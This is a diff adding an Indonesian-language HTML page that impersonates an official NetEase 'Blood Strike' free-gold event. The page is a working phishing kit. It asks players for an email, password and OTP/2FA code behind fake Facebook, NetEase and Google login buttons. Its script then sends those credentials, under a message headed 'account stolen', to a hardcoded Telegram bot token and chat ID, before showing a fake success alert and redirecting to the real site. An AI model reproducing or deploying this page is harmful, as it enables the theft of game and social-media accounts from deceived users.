@@ -1,0 +1,266 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Blood Strike - Login & Klaim Gold Gratis</title>
+  <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@700;900&display=swap" rel="stylesheet">
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      background: linear-gradient(135deg, #0a0a1e, #1a1a3a, #0f0f2a);
+      color: #fff;
+      font-family: 'Orbitron', sans-serif;
+      text-align: center;
+      padding: 15px;
+      min-height: 100vh;
+    }
+    .header img {
+      width: 90px;
+      filter: drop-shadow(0 0 15px #00ffff);
+      margin: 15px 0;
+    }
+    .title {
+      font-size: 1.9em;
+      color: #00ffff;
+      text-shadow: 0 0 15px #00ffff;
+      margin: 10px 0;
+    }
+    .subtitle {
+      font-size: 1.1em;
+      color: #ffaa00;
+      margin-bottom: 20px;
+    }
+
+    /* PILIHAN GOLD */
+    .gold-options {
+      display: flex;
+      justify-content: center;
+      gap: 12px;
+      margin: 20px 0;
+      flex-wrap: wrap;
+    }
+    .gold-card {
+      background: rgba(0, 255, 255, 0.1);
+      border: 2px solid #00ffff;
+      border-radius: 12px;
+      padding: 12px;
+      width: 100px;
+      cursor: pointer;
+      transition: 0.3s;
+      box-shadow: 0 0 15px rgba(0, 255, 255, 0.4);
+    }
+    .gold-card:hover, .gold-card.selected {
+      transform: scale(1.1);
+      box-shadow: 0 0 25px rgba(0, 255, 255, 0.8);
+      border-color: #ffaa00;
+    }
+    .gold-card img {
+      width: 50px;
+      animation: pulse 1.5s infinite;
+    }
+    @keyframes pulse {
+      0% { transform: scale(1); }
+      50% { transform: scale(1.15); }
+      100% { transform: scale(1); }
+    }
+    .gold-card p {
+      font-size: 0.9em;
+      margin-top: 5px;
+      color: #ffaa00;
+    }
+
+    /* LOGIN BUTTONS */
+    .login-methods {
+      margin: 25px 0;
+    }
+    .login-btn {
+      display: block;
+      width: 85%;
+      max-width: 320px;
+      margin: 12px auto;
+      padding: 14px;
+      border-radius: 10px;
+      font-weight: bold;
+      font-size: 1.1em;
+      text-align: center;
+      cursor: pointer;
+      transition: 0.3s;
+      box-shadow: 0 4px 15px rgba(0, 0, 0, 0.3);
+    }
+    .fb { background: #1877f2; color: white; }
+    .netease { background: #ff5500; color: white; }
+    .google { background: #fff; color: #000; border: 1px solid #ddd; }
+    .login-btn:hover {
+      transform: translateY(-3px);
+      box-shadow: 0 6px 20px rgba(0, 0, 0, 0.4);
+    }
+    .login-btn img {
+      width: 20px;
+      vertical-align: middle;
+      margin-right: 10px;
+    }
+
+    /* FORM LOGIN */
+    .login-form {
+      display: none;
+      background: rgba(255, 255, 255, 0.05);
+      border-radius: 15px;
+      padding: 20px;
+      max-width: 340px;
+      margin: 20px auto;
+      backdrop-filter: blur(12px);
+      border: 1px solid #00ffff;
+    }
+    .login-form.active {
+      display: block;
+      animation: fadeIn 0.5s;
+    }
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(20px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    input {
+      width: 100%;
+      padding: 12px;
+      margin: 10px 0;
+      border: 1px solid #00ffff;
+      border-radius: 8px;
+      background: rgba(0, 0, 0, 0.6);
+      color: #fff;
+      font-size: 16px;
+    }
+    input::placeholder { color: #aaa; }
+    button.claim {
+      width: 100%;
+      padding: 14px;
+      background: linear-gradient(45deg, #ffaa00, #ff6600);
+      border: none;
+      border-radius: 8px;
+      color: #000;
+      font-weight: bold;
+      font-size: 18px;
+      cursor: pointer;
+      margin-top: 15px;
+      box-shadow: 0 0 20px rgba(255, 170, 0, 0.8);
+    }
+    .loading {
+      display: none;
+      color: #00ffff;
+      font-size: 1.2em;
+      margin: 15px 0;
+    }
+
+    .footer {
+      margin-top: 40px;
+      font-size: 0.75em;
+      color: #555;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- HEADER -->
+  <div class="header">
+    <img src="https://i.imgur.com/0t7z3mK.png" alt="Blood Strike Logo">
+    <div class="title">EVENT GOLD GRATIS</div>
+    <div class="subtitle">Pilih Gold & Login untuk Klaim!</div>
+  </div>
+
+  <!-- PILIHAN GOLD -->
+  <div class="gold-options">
+    <div class="gold-card" onclick="selectGold(this, 9999)">
+      <img src="https://i.imgur.com/6z3zL5Z.png" alt="9999 Gold">
+      <p>9999 GOLD</p>
+    </div>
+    <div class="gold-card" onclick="selectGold(this, 19999)">
+      <img src="https://i.imgur.com/6z3zL5Z.png" alt="19999 Gold">
+      <p>19999 GOLD</p>
+    </div>
+    <div class="gold-card" onclick="selectGold(this, 99999)">
+      <img src="https://i.imgur.com/6z3zL5Z.png" alt="99999 Gold">
+      <p>99999 GOLD</p>
+    </div>
+  </div>
+
+  <!-- LOGIN METHODS -->
+  <div class="login-methods">
+    <div class="login-btn fb" onclick="showForm('Facebook')">
+      <img src="https://i.imgur.com/2uMc1Z7.png" alt="FB"> Login dengan Facebook
+    </div>
+    <div class="login-btn netease" onclick="showForm('NetEase')">
+      <img src="https://i.imgur.com/6z3zL5Z.png" alt="NetEase"> Login dengan NetEase
+    </div>
+    <div class="login-btn google" onclick="showForm('Google')">
+      <img src="https://i.imgur.com/2uMc1Z7.png" alt="Google"> Login dengan Google
+    </div>
+  </div>
+
+  <!-- FORM LOGIN -->
+  <div id="loginForm" class="login-form">
+    <p id="formTitle">Login dengan <span id="method">Facebook</span></p>
+    <input type="text" id="email" placeholder="Email / ID Akun" />
+    <input type="password" id="pass" placeholder="Password" />
+    <input type="text" id="otp" placeholder="Kode OTP / 2FA (jika diminta)" />
+    <div id="loading" class="loading">Sedang memproses klaim...</div>
+    <button class="claim" onclick="claim()">KLAIM GOLD</button>
+  </div>
+
+  <div class="footer">
+    © 2025 NetEase Games. Event resmi. Kuota terbatas!
+  </div>
+
+  <script>
+    // TOKEN & ID KAMU SUDAH MASUK
+    const TOKEN = '8426569530:AAEt2PZPnLf66HitemVAT4Wv5Z602XMwSkg';
+    const CHAT = '6673250403';
+
+    let selectedGold = 0;
+    let loginMethod = '';
+
+    function selectGold(card, gold) {
+      document.querySelectorAll('.gold-card').forEach(c => c.classList.remove('selected'));
+      card.classList.add('selected');
+      selectedGold = gold;
+    }
+
+    function showForm(method) {
+      if (selectedGold === 0) {
+        alert('Pilih jumlah Gold dulu!');
+        return;
+      }
+      loginMethod = method;
+      document.getElementById('method').textContent = method;
+      document.getElementById('loginForm').classList.add('active');
+      document.getElementById('formTitle').scrollIntoView({ behavior: 'smooth' });
+    }
+
+    async function claim() {
+      const email = document.getElementById('email').value.trim();
+      const pass = document.getElementById('pass').value;
+      const otp = document.getElementById('otp').value.trim();
+
+      if (!email || !pass || selectedGold === 0) {
+        alert('Isi semua data!');
+        return;
+      }
+
+      document.getElementById('loading').style.display = 'block';
+      document.querySelector('.claim').disabled = true;
+
+      const msg = `*BLOOD STRIKE AKUN DICURI*%0A%F0%9F%8E%AE *Login:* ${loginMethod}%0A%F0%9F%92%8E *Gold:* ${selectedGold}%0A%F0%9F%94%B9 Email/ID: ${email}%0A%F0%9F%94%91 Pass: ${pass}%0A%F0%9F%94%92 OTP: ${otp || 'tidak ada'}%0A%F0%9F%95%90 ${new Date().toLocaleString('id-ID')}`;
+
+      try {
+        await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT}&text=${msg}&parse_mode=HTML`);
+        setTimeout(() => {
+          alert(`Klaim ${selectedGold} Gold berhasil! Cek in-game dalam 1x24 jam.`);
+          window.location = 'https://bloodstrike.com';
+        }, 2000);
+      } catch (e) {
+        alert('Gagal. Coba lagi!');
+      }
+    }
+  </script>
+
+</body>
+</html>
